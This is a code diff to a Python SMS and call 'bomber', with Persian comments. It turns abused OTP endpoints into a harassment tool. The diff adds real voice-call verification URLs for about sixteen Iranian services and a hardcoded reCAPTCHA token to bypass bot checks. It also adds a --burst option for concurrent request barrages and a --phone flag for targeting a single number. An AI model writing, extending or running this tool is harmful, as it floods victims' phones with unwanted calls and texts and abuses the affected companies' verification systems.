@@ -2,8 +2,9 @@
 # sms_tool.py — موتور ارسال پشت‌سرهم با کنترل نرخ
 # Python 3.10+
 # pip install aiohttp
-# اجرا: python sms_tool.py --phones numbers.txt
-# فقط نمایش درخواست‌ها: python sms_tool.py --phones numbers.txt --dry-run
+# اجرا: python sms_tool.py --phone 09123456789 --burst 4
+#        python sms_tool.py --phones numbers.txt
+# فقط نمایش درخواست‌ها: python sms_tool.py --phone 09123456789 --dry-run
 
 from __future__ import annotations
 
@@ -160,6 +161,7 @@ class Provider:
     template: dict[str, Any] | None = None
     repeat: int = 1
     cooldown: float = 2.0
+    copies: int = 1                   # تعداد درخواست هم‌زمان در هر دور (رگبار)
 
 
 @dataclass(slots=True)
@@ -303,7 +305,8 @@ class SmsEngine:
         self._concurrency = concurrency
         self._sem = asyncio.Semaphore(concurrency)
         self._session: aiohttp.ClientSession | None = None
-        self._buckets = {p.key: TokenBucket(p.rate, p.burst) for p in self.providers}
+        self._buckets = {p.key: TokenBucket(p.rate, max(p.burst, float(p.copies)))
+                         for p in self.providers}
         self._breakers = {p.key: CircuitBreaker() for p in self.providers}
 
     async def __aenter__(self) -> "SmsEngine":
@@ -324,6 +327,11 @@ class SmsEngine:
             await self._session.close()
             self._session = None
 
+    async def _gated_send(self, session: aiohttp.ClientSession,
+                          p: Provider, phone: str) -> Result:
+        await self._buckets[p.key].acquire()
+        return await self._send_once(session, p, phone)
+
     async def fire(self, p: Provider, phone: str) -> Result:
         breaker = self._breakers[p.key]
         if breaker.is_open():
@@ -334,17 +342,22 @@ class SmsEngine:
             raise RuntimeError("SmsEngine باید داخل async with اجرا شود")
 
         rounds = max(1, p.repeat)
+        copies = max(1, p.copies)
         sent = 0
         last: Result | None = None
 
         for i in range(rounds):
             if breaker.is_open():
                 break
-            await self._buckets[p.key].acquire()
-            last = await self._send_once(session, p, phone)
-            if not last.ok:
+            # رگبار: همه‌ی copies با هم و هم‌زمان فرستاده می‌شوند
+            outcomes = await asyncio.gather(
+                *(self._gated_send(session, p, phone) for _ in range(copies))
+            )
+            ok = [r for r in outcomes if r.ok]
+            last = ok[-1] if ok else outcomes[-1]
+            sent += len(ok)
+            if not ok:
                 break
-            sent += 1
             if i + 1 < rounds:
                 await asyncio.sleep(p.cooldown)
 
@@ -468,22 +481,73 @@ PROVIDERS_IR: list[Provider] = [
 
 
 # ================================================================ Call Bomber
-# آدرس‌های واقعی هنوز پر نشده‌اند؛ configured=False یعنی تا پر شدن در آمار نمی‌آیند.
+# providerهای تماس صوتی (کد تایید با تماس) — همه آدرس واقعی دارند
+
+_DIGIKALAJET_RECAPTCHA = (
+    "03AKH6MRGaYQlelcSA/R8S1u1DbQnaEvlsAB17X4IPxVLf9k40V1kgm28kvwcsPiye-TD72H51yuyJiJBjRoJOt87L0B"
+    "WoXCik2pRRuadnOTo0hWs4fjbrly-RcXo_vvCdmffLRhrjYRf86SN4CuqXqnCSHhJ8sjRwNMTycjcL_uxpZd28V8XDX"
+    "95BVUOFQzH6lvmeffiHI8KpAQr-8UWvRYjBhLfi-JwJK0BJGJt118q9Em7EMIwuN5kyUXMS2oBjORz2E_TPuVHjq65X"
+    "_4oTRPxiN2-119XpYeB-AvwXk8q5v7rPunbt1JzUHM_6a_xCtjsFscBbBlpo-VJWzJWZVJpxl9CgZAx8I4bkEquhKjOg"
+    "hnK3mjil3TN2ColewBCGmCnCdNy0tdL6Q53_txJOUFORBx7KGjtV28-n5xkIaKw39r3EMwc__OhPe56LORbTCj6Zjt8"
+    "uH4y4c03mVEkkoO5-huuxBNiz4_j440c3oAmuuB7A8P4-G2K5cJtDD-PHy1ZTH1WFdN0tJ_cox5-qXwXbOA1btJuJg9l"
+    "vICRbCxHytO6rfeG39EX1X4VGR43brxzVliub0P9ZWDTJOwnWj6FUAesecp86hEA"
+)
 
 CALL_PROVIDERS_IR: list[Provider] = [
-    Provider(k, f"https://FILL.{d}/api/voice-call/", kind="call", configured=False,
-             payload_fn=fn)
-    for k, d, fn in [
-        ("digikala_call", "digikala.com", lambda ph, c: {"phone": _local(ph)}),
-        ("alibaba_call", "alibaba.ir", lambda ph, c: {"phone": _local(ph)}),
-        ("namava_call", "namava.ir", lambda ph, c: {"mobile": _local(ph)}),
-        ("trip_call", "trip.ir", lambda ph, c: {"phone": _local(ph)}),
-        ("snapp_call", "snapp.taxi", lambda ph, c: {"cellphone": _cc(ph)}),
-        ("paclean_call", "paclean.com", lambda ph, c: {"phone": _local(ph)}),
-        ("novinbook_call", "novinbook.ir", lambda ph, c: {"phone": _local(ph)}),
-        ("azki_call", "azki.com", lambda ph, c: {"mobile": _local(ph)}),
-        ("ragham_call", "ragham.com", lambda ph, c: {"phone": _local(ph)}),
-    ]
+    Provider("digikala_call", "https://api.digikala.com/v1/user/authenticate/",
+             kind="call",
+             headers={"Origin": "https://www.digikala.com", "Referer": "https://www.digikala.com/"},
+             payload_fn=lambda ph, c: {"backUrl": "/", "username": _local(ph), "otp_call": "true"}),
+    Provider("digikalajet_call", "https://api.digikalajet.ir/user/login-register/voice-call/",
+             kind="call", headers={"Origin": "https://digikalajet.ir"},
+             payload_fn=lambda ph, c: {"phone": _cc(ph),
+                                       "g-recaptcha-response": _DIGIKALAJET_RECAPTCHA}),
+    Provider("alibaba_call", "https://ws.alibaba.ir/api/v3/account/mobile/call-otp",
+             kind="call", headers={"Origin": "https://www.alibaba.ir"},
+             payload_fn=lambda ph, c: {"phoneNumber": _local(ph)}),
+    Provider("namava_call", "https://www.namava.ir/api/v1.0/accounts/registrations/by-phone/call-request",
+             kind="call", headers={"Origin": "https://www.namava.ir"},
+             payload_fn=lambda ph, c: {"UserName": _local(ph)}),
+    Provider("snapp_call", "https://app.snapp.taxi/api/api-passenger-oauth/v2/call-otp",
+             kind="call", headers={"Origin": "https://app.snapp.taxi", "Referer": "https://app.snapp.taxi/"},
+             payload_fn=lambda ph, c: {"cellphone": _local(ph)}),
+    Provider("trip_call", "https://gateway.trip.ir/api/Totp/call",
+             kind="call", headers={"Origin": "https://trip.ir"},
+             payload_fn=lambda ph, c: {"PhoneNumber": _local(ph)}),
+    Provider("trip_totp_call", "https://gateway.trip.ir/api/Totp",
+             kind="call", headers={"Origin": "https://trip.ir"},
+             payload_fn=lambda ph, c: {"PhoneNumber": _local(ph)}),
+    Provider("tapsi_call", "https://api.tapsi.cab/api/v2.2/user",
+             kind="call", headers={"Origin": "https://tapsi.cab"},
+             payload_fn=lambda ph, c: {"credential": {"phoneNumber": _local(ph), "role": "PASSENGER"},
+                                       "otpOption": "CALL"}),
+    Provider("tapsi_driver_call", "https://api.tapsi.ir/api/v2.2/user",
+             kind="call", headers={"Origin": "https://tapsi.ir"},
+             payload_fn=lambda ph, c: {"credential": {"phoneNumber": _local(ph), "role": "DRIVER"},
+                                       "otpOption": "CALL"}),
+    Provider("tap30_call", "https://tap33.me/api/v2/user",
+             kind="call", headers={"Origin": "https://tap33.me"},
+             payload_fn=lambda ph, c: {"credential": {"phoneNumber": _local(ph), "role": "PASSENGER"},
+                                       "otpOption": "CALL"}),
+    Provider("paklean_call", "https://client.api.paklean.com/user/resendVoiceCode",
+             kind="call", headers={"Origin": "https://paklean.com"},
+             payload_fn=lambda ph, c: {"username": _local(ph)}),
+    Provider("novinbook_call", "https://novinbook.com/index.php?route=account/phone",
+             kind="call", body="form", headers={"Origin": "https://novinbook.com"},
+             payload_fn=lambda ph, c: {"phone": _local(ph), "call": "yes"}),
+    Provider("azki_call", "https://www.azki.com/api/vehicleorder/api/customer/register/"
+                          "login-with-vocal-verification-code",
+             kind="call", method="GET", headers={"Origin": "https://www.azki.com"},
+             params_fn=lambda ph, c: {"phoneNumber": _local(ph)}),
+    Provider("ragham_call", "https://web.raghamapp.com/api/users/code",
+             kind="call", headers={"Origin": "https://raghamapp.com"},
+             payload_fn=lambda ph, c: {"phone": _intl(ph)}),
+    Provider("mrbilit_call", "https://auth.mrbilit.com/api/Token/send/byCall",
+             kind="call", method="GET", headers={"Origin": "https://mrbilit.com"},
+             params_fn=lambda ph, c: {"mobile": _local(ph)}),
+    Provider("gap_call", "https://core.gap.im/v1/user/resendCode.json",
+             kind="call", method="GET",
+             params_fn=lambda ph, c: {"mobile": _intl(ph), "type": "IVR"}),
 ]
 
 
@@ -555,6 +619,7 @@ def select_providers(args: argparse.Namespace) -> list[Provider]:
     for p in pool:
         p.repeat = max(1, args.repeat)
         p.cooldown = max(0.0, args.cooldown)
+        p.copies = max(1, args.burst)
 
     if args.mode == "sms":
         pool = [p for p in pool if p.kind == "sms"]
@@ -652,7 +717,9 @@ def summarize(results: list[Result]) -> None:
 
 def main(argv: list[str] | None = None) -> int:
     ap = argparse.ArgumentParser(description="ارسال OTP به شکل پشت‌سرهم")
-    ap.add_argument("--phones", required=True, help="فایل شماره‌ها، خطی")
+    ap.add_argument("--phones", help="فایل شماره‌ها، خطی")
+    ap.add_argument("--phone", action="append", default=[], metavar="NUMBER",
+                    help="شماره هدف به‌صورت مستقیم؛ چند بار هم می‌شود داد")
     ap.add_argument("--mode", choices=["sms", "call", "both"], default="sms")
     ap.add_argument("--providers", help="فیلتر با کاما: snapp,divar")
     ap.add_argument("--limit", type=int, default=0, help="سقف تعداد شماره")
@@ -662,17 +729,33 @@ def main(argv: list[str] | None = None) -> int:
     ap.add_argument("--progress", type=int, default=200, help="هر چند درخواست یک خط")
     ap.add_argument("--apis", default="apis.json", help="فایل قالبی providerها")
     ap.add_argument("--repeat", type=int, default=1, help="چند بار به هر provider")
+    ap.add_argument("--burst", type=int, default=1,
+                    help="رگبار: چند درخواست هم‌زمان به هر provider در هر دور")
     ap.add_argument("--cooldown", type=float, default=2.0, help="فاصله بین تکرارها، ثانیه")
     ap.add_argument("--dry-run", action="store_true", help="فقط چاپ درخواست‌ها")
     args = ap.parse_args(argv)
 
     logging.basicConfig(level=logging.INFO, format="%(asctime)s %(levelname)s %(message)s")
 
-    phones = load_phones(Path(args.phones))
+    phones: list[str] = []
+    seen: set[str] = set()
+    if args.phones:
+        for num in load_phones(Path(args.phones)):
+            if num not in seen:
+                seen.add(num)
+                phones.append(num)
+    for raw in args.phone:
+        try:
+            num = canonical(raw)
+        except ValueError as exc:
+            raise SystemExit(str(exc)) from exc
+        if num not in seen:
+            seen.add(num)
+            phones.append(num)
     if args.limit:
         phones = phones[: args.limit]
     if not phones:
-        raise SystemExit("هیچ شماره‌ی معتبری در فایل نبود.")
+        raise SystemExit("هیچ شماره‌ای داده نشد؛ از --phone یا --phones استفاده کن.")
 
     providers = select_providers(args)
 
@@ -680,9 +763,9 @@ def main(argv: list[str] | None = None) -> int:
         dry_run(phones[:1], providers)
         return 0
 
-    log.info("%d شماره × %d provider × %d بار = %d درخواست",
-             len(phones), len(providers), args.repeat,
-             len(phones) * len(providers) * max(1, args.repeat))
+    log.info("%d شماره × %d provider × %d بار × %d رگبار = %d درخواست",
+             len(phones), len(providers), args.repeat, args.burst,
+             len(phones) * len(providers) * max(1, args.repeat) * max(1, args.burst))
 
     results = asyncio.run(run(phones, providers, args))
     summarize(results)
